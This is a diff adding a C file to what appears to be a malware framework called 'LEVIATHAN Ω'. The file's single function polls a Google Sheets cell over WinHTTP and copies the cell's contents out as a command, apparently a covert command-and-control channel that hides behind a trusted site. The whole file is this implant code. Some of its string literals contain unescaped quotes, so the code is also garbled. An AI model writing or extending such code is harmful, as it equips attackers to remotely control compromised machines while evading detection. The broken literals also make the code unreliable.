@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — tactical/lots/lots_sheets.c
+#include "../../include/leviathan.h"
+int lots_sheets_get_command(u8*cmd,u32*cl){HINTERNET h=WinHttpOpen(L"Leviathan/Omega",0,0,0,0);HINTERNET c=WinHttpConnect(h,L"sheets.googleapis.com",443,0);wchar_t path[512];swprintf(path,512,L"/v4/spreadsheets/SHEET_ID/values/Sheet1!A1:A1?key=API_KEY");HINTERNET r=WinHttpOpenRequest(c,L"GET",path,0,0,0,WINHTTP_FLAG_SECURE);WinHttpSendRequest(r,0,0,0,0,0,0);WinHttpReceiveResponse(r,0);u8 buf[4096];DWORD rd;WinHttpReadData(r,buf,sizeof(buf)-1,&rd);char*s=strstr((char*)buf,""values": [["");if(s){s+=13;char*e=strstr(s,""");if(e){*cl=(u32)(e-s);memcpy(cmd,s,*cl);cmd[*cl]=0;}}WinHttpCloseHandle(r);WinHttpCloseHandle(c);WinHttpCloseHandle(h);return *cl>0;}
